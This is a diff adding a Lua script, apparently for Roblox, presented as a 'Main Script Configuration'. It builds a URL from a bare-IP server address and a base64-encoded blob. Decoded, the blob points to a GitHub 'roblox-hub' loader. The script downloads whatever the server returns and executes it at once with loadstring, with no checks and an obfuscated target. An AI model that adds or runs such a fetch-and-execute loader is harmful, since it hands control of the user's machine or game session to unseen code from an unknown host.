@@ -1,0 +1,26 @@
+-- Main Script Configuration
+local apiEndpoint = "http://109.71.240.235:3910/api/run/"
+local encodedData = "eyJpZCI6ImZmMGZjNWQ4LWU3ZTUtNDA0Yi04M2RlLTgxZDc4Y2MzZDc2NCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJjdXN0b20iLCJ1cmwiOiJsb2Fkc3RyaW5nKGdhbWU6SHR0cEdldChcImh0dHBzOi8vcmF3LmdpdGh1YnVzZXJjb250ZW50LmNvbS9kZWxhZGllcnh6L3JvYmxveC5odWJ2Mi9yZWZzL2hlYWRzL21haW4vcm9ibG94LWh1YlwiKSkoKSJ9fQ"
+
+-- Function to load and execute the remote script
+local function executeRemoteScript()
+    local fullUrl = apiEndpoint .. encodedData
+    
+    local success, scriptContent = pcall(function()
+        return game:HttpGet(fullUrl)
+    end)
+
+    if success then
+        local run, err = loadstring(scriptContent)
+        if run then
+            run()
+        else
+            warn("Failed to compile script: " .. tostring(err))
+        end
+    else
+        warn("Failed to fetch script from server.")
+    end
+end
+
+-- Run the process
+executeRemoteScript()
